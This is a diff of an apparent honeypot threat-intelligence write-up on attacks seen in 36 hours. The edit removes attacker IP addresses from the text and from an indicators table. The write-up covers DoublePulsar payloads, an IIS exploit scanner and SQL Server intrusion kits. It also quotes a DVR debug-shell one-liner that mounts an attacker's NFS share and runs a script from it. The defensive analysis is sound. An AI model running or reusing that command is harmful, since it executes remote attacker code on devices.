@@ -43,7 +43,7 @@ are from the first 36 hours. Links and addresses are defanged
 
 That worm isn't the only old thing out there. Malware doesn't retire. It keeps running on machines nobody looks after.
 
-**DoublePulsar, nine years on.** `103.113.172[.]5` sent EternalBlue over SMB1 and asked whether the DoublePulsar
+**DoublePulsar, nine years on.** One machine sent EternalBlue over SMB1 and asked whether the DoublePulsar
 backdoor was installed. My honeypot said yes. It pushed a 103,936-byte payload, about 6 KB of shellcode followed by a
 97,792-byte Windows program, and it sent the same payload twice. **MalwareBazaar had neither the payload nor the
 program.** I've shared both; the program is listed there now, the payload isn't yet (checked on 12-23). There are far fewer unpatched SMB1 machines than in 2017, but someone is still
@@ -64,7 +64,7 @@ same worm earlier this year, in ["Four Seconds to Botnet"](https://isc.sans.edu/
 There was no sign-in, just a debug-shell command:
 
 ```
-cd /var;umount -f x;mkdir x;mount -o intr,nolock,tcp,exec 37.49.229[.]65:/srv/nfs/share x;sh x/dvr.sh
+cd /var;umount -f x;mkdir x;mount -o intr,nolock,tcp,exec <its server>:/srv/nfs/share x;sh x/dvr.sh
 ```
 
 The device mounts the attacker's NFS share and runs the script straight from it, so it needs no `wget` and writes
@@ -88,7 +88,7 @@ program spreads itself. One of its two payload hosts sits inside the same /24 as
 was real](/blog/honeypot-failed-the-test/).
 
 **NemesIIS.** Microsoft patched NemesIIS (CVE-2026-142748, classic ASP.NET on IIS, CVSS 9.8) on December 8, and
-CISA lists it as exploited. On day one, a scanner calling itself `nemesiis-go` (`188.166.43[.]83`) sent 817 requests
+CISA lists it as exploited. On day one, a scanner calling itself `nemesiis-go` sent 817 requests
 to one server's web port, in two bursts. They cycled through 242 combinations: 11 paths (Outlook on the web, Citrix, RD
 Web, ActiveSync, WSUS ...) times 22 .NET builds.
 
@@ -108,7 +108,7 @@ read those visits as more checks, and they weren't.
 
 The GPU server runs a fake SQL Server that lets a weak `sa` password in. Two kits showed up.
 
-**Kit one, "Potato"**: first from `93.91.197[.]34`, and from 14 addresses in all, mostly in China. One session of
+**Kit one, "Potato"**: from 14 addresses in all, mostly in China. One session of
 44 batches:
 
 - It drops `xp_cmdshell` and the OLE and registry procedures, then re-creates and turns on `xp_cmdshell`. It switches
@@ -161,20 +161,12 @@ address on one belongs to a victim, and victims don't belong on a blocklist.
 
 ## Indicators
 
-Addresses are defanged. An address can be a victim's machine, or have changed hands since, so treat a match as a reason to look,
-not as proof. Anything an attacker made for one target is left out. The worm's own addresses
+The attackers' server addresses are left out on purpose: many of those machines belong to victims, and addresses change hands.
+Anything an attacker made for one target is left out, too. The worm's own addresses
 are left out: they belong to its victims.
 
 | Indicator | What it is |
 |---|---|
-| `45.198.224[.]34` | "spider" payload host (Spamhaus DROP) |
-| `103.113.172[.]5` | EternalBlue and DoublePulsar payload |
-| `37.49.229[.]65`, `185.81.115[.]158` | NFS shares for the DVR loader |
-| `188.166.43[.]83` | NemesIIS scanner |
-| `103.177.240[.]198` | NemesIIS proof-of-concept that went on to try commands |
-| `93.91.197[.]34` | SQL Server "Potato" kit |
-| `103.79.78[.]162`, `107.148.13[.]151` | servers the SQL Server programs call |
-| `143.203.219[.]172` | server of the TV box flood tool |
 | `/dev/.sp` with `SPIDER_NAME=selfrep` | the "spider" router dropper |
 | `nemesiis-go` | the NemesIIS scanner's User-Agent |
 | Windows user `k8h3d` | the back door of the Beapy / PCASTLE worm |
